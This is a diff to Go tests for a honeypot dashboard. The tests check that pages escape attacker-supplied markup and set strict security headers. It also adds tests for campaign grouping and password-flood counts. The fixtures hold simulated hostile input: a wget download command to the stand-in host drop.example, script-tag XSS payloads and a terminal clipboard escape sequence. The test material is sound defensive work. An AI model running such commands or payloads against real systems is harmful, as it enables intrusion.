@@ -19,6 +19,7 @@ import (
 	"time"
 
 	"github.com/the-it-dept/honeypot/internal/event"
+	"github.com/the-it-dept/honeypot/internal/evidence"
 	"github.com/the-it-dept/honeypot/internal/quarantine"
 	"github.com/the-it-dept/honeypot/internal/record"
 	"github.com/the-it-dept/honeypot/internal/store"
@@ -48,7 +49,8 @@ func newServer(t *testing.T, tok string) (*Server, *store.Recent) {
 	if err != nil {
 		t.Fatal(err)
 	}
-	bus := event.NewBus("test", st, re, x, l, asked)
+	book := evidence.New()
+	bus := event.NewBus("test", st, re, x, l, asked, book)
 	rec := &record.Dir{Path: dir + "/recordings"}
 	r := rec.Start("sess1", 80, 24)
 	r.Output([]byte("root@host:~# \x1b]52;c;aGk=\a\x1b[31mhi\x1b[0m\x1b[6n" + nasty))
@@ -71,7 +73,7 @@ func newServer(t *testing.T, tok string) (*Server, *store.Recent) {
 	small := &quarantine.Store{Dir: dir + "/samples", MaxFile: 1}
 	small.Put([]byte("too large"))
 	t.Cleanup(func() { _ = l.Close() })
-	return New(Options{Token: tok, Version: "test", Sensor: "sensor-1", Stats: st, Recent: re, Index: x, Prompts: asked, Events: dir + "/events", EventLog: l, Bus: bus, Active: func() int { return 3 }, Recordings: rec,
+	return New(Options{Token: tok, Version: "test", Sensor: "sensor-1", Stats: st, Recent: re, Index: x, Prompts: asked, Evidence: book, Events: dir + "/events", EventLog: l, Bus: bus, Active: func() int { return 3 }, Recordings: rec,
 		Samples: fstest.MapFS{sum: {Data: []byte("\x7fELF<script>")}, "../x": {}, "note": {Data: []byte("not a sample")}}, Quarantine: small, Turned: func() (uint64, uint64) { return 2, 5 }}), re
 }
 
@@ -87,33 +89,102 @@ func get(s *Server, path string, change ...func(*http.Request)) *httptest.Respon
 }
 
 var allPages = []string{"/", "/live", "/sessions", "/sessions?all=1&q=" + url.QueryEscape(nasty), "/sessions?service=" + url.QueryEscape(nasty), "/sessions/sess1", "/sessions/sess2",
-	"/credentials", "/credentials?range=all", "/commands", "/commands?range=all", "/prompts", "/prompts?q=" + url.QueryEscape(nasty), "/sessions?interactive=1&before=99999999999999999999", "/samples", "/samples/" + sum}
+	"/credentials", "/credentials?range=all", "/commands", "/commands?range=all", "/prompts", "/prompts?q=" + url.QueryEscape(nasty), "/sessions?interactive=1&before=99999999999999999999", "/samples", "/samples/" + sum,
+	"/campaigns", "/campaigns?range=all", "/new", "/new?range=all", "/visitors", "/visitors?scripts=1&range=all"}
 
 func TestPagesHoldNoMarkupFromAttackers(t *testing.T) {
 	s, _ := newServer(t, "")
-	inline := regexp.MustCompile(`(?i)<script(?: type="module")? src="/static/[a-z]+\.js"></script>`)
-	attr := regexp.MustCompile(`(?i)<[^>]*\s(on\w+|style)=`)
-	quoted := regexp.MustCompile(`="[^"]*"`) // what is inside quotes cannot be an attribute
 	for _, p := range allPages {
-		w := get(s, p)
-		b := w.Body.String()
-		if w.Code != http.StatusOK {
-			t.Fatalf("%s: %d %s", p, w.Code, b)
-		}
-		rest := inline.ReplaceAllString(b, "")
-		if strings.Contains(strings.ToLower(rest), "<script") || strings.Contains(rest, "<img") || attr.MatchString(quoted.ReplaceAllString(rest, `=""`)) || strings.ContainsAny(rest, "\x1b\u202e") {
-			t.Errorf("%s holds markup or controls from an attacker", p)
-		}
-		if regexp.MustCompile(`(?i)href="\s*(javascript|http)`).MatchString(rest) {
-			t.Errorf("%s links to something an attacker chose", p)
-		}
-		csp := w.Header().Get("Content-Security-Policy")
-		if !strings.Contains(csp, "default-src 'none'") || strings.Contains(csp, "unsafe") || w.Header().Get("X-Content-Type-Options") != "nosniff" {
-			t.Errorf("%s: headers %v", p, w.Header())
-		}
+		safe(t, s, p)
 	}
 	if b := get(s, "/sessions/sess1").Body.String(); !strings.Contains(b, "alert(1)") || !strings.Contains(b, `data-recording="/recordings/sess1"`) {
 		t.Error("the session page lacks its events or its recording")
+	}
+}
+
+var (
+	ourScript = regexp.MustCompile(`(?i)<script(?: type="module")? src="/static/[a-z]+\.js"></script>`)
+	handler   = regexp.MustCompile(`(?i)<[^>]*\s(on\w+|style)=`)
+	quoted    = regexp.MustCompile(`="[^"]*"`) // what is inside quotes cannot be an attribute
+	outwards  = regexp.MustCompile(`(?i)href="\s*(javascript|http)`)
+)
+
+// safe gets a page and looks for what an attacker may have put there.
+func safe(t *testing.T, s *Server, path string) string {
+	t.Helper()
+	w := get(s, path)
+	b := w.Body.String()
+	if w.Code != http.StatusOK {
+		t.Fatalf("%s: %d %s", path, w.Code, b)
+	}
+	rest := ourScript.ReplaceAllString(b, "")
+	if strings.Contains(strings.ToLower(rest), "<script") || strings.Contains(rest, "<img") || handler.MatchString(quoted.ReplaceAllString(rest, `=""`)) || strings.ContainsAny(rest, "\x1b\u202e") {
+		t.Errorf("%s holds markup or controls from an attacker", path)
+	}
+	if outwards.MatchString(rest) {
+		t.Errorf("%s links to something an attacker chose", path)
+	}
+	csp := w.Header().Get("Content-Security-Policy")
+	if !strings.Contains(csp, "default-src 'none'") || strings.Contains(csp, "unsafe") || w.Header().Get("X-Content-Type-Options") != "nosniff" {
+		t.Errorf("%s: headers %v", path, w.Header())
+	}
+	return b
+}
+
+func TestCampaignPages(t *testing.T) {
+	s, _ := newServer(t, "")
+	for i, a := range []string{"192.0.2.9", "203.0.113.77", "198.51.100.200"} {
+		e := event.Event{Session: fmt.Sprint("camp", i), Service: "ssh", SrcIP: netip.MustParseAddr(a), Time: time.Now()}
+		for _, k := range []event.Kind{event.ConnOpen, event.Command, event.FileUpload, event.ConnClose} {
+			x := e
+			x.Kind = k
+			switch k {
+			case event.Command:
+				x.Command = "wget http://drop.example/<script>alert(1)</script>; echo " + nasty
+			case event.FileUpload:
+				x.SHA256, x.Size, x.File = strings.Repeat("cd", 32), 900, nasty
+			}
+			s.o.Evidence.Write(x)
+		}
+	}
+	l := s.o.Evidence.Campaigns(time.Time{})
+	if len(l) != 1 || l[0].Sessions != 3 || l[0].Networks != 3 {
+		t.Fatalf("campaigns %+v", l)
+	}
+	if b := safe(t, s, "/campaigns"); !strings.Contains(b, `href="/campaigns/`+l[0].ID+`"`) {
+		t.Error("the campaign is not in the list")
+	}
+	b := safe(t, s, "/campaigns/"+l[0].ID)
+	for _, want := range []string{"3 sessions from 3 networks", `href="/samples/` + strings.Repeat("cd", 32) + `"`, "203.0.113.77", "drop.example"} {
+		if !strings.Contains(b, want) {
+			t.Errorf("the page of the campaign lacks %q", want)
+		}
+	}
+	if b := safe(t, s, "/new"); !strings.Contains(b, "drop.example") {
+		t.Error("what is new is not on its page")
+	}
+	if w := get(s, "/campaigns/nosuch"); w.Code != http.StatusNotFound {
+		t.Errorf("a campaign that is not there: %d", w.Code)
+	}
+}
+
+// TestAFloodDoesNotLookLikeMuch sends more different passwords than a list keeps, so that the last ones stand there with
+// the counts of others.
+func TestAFloodDoesNotLookLikeMuch(t *testing.T) {
+	s, _ := newServer(t, "")
+	at := time.Now()
+	try := func(pw string) {
+		s.o.Stats.Write(event.Event{Kind: event.Login, Time: at, SrcIP: netip.MustParseAddr("192.0.2.9"), User: "root", Password: pw})
+	}
+	for range 3 {
+		try("real")
+	}
+	for i := range 1000 {
+		try(fmt.Sprint("flood", i))
+	}
+	b := get(s, "/credentials").Body.String()
+	if !regexp.MustCompile(`1–\d+`).MatchString(b) || strings.Index(b, "real") > strings.Index(b, "flood") {
+		t.Error("a password that was tried once stands there as if it had been tried often")
 	}
 }
 
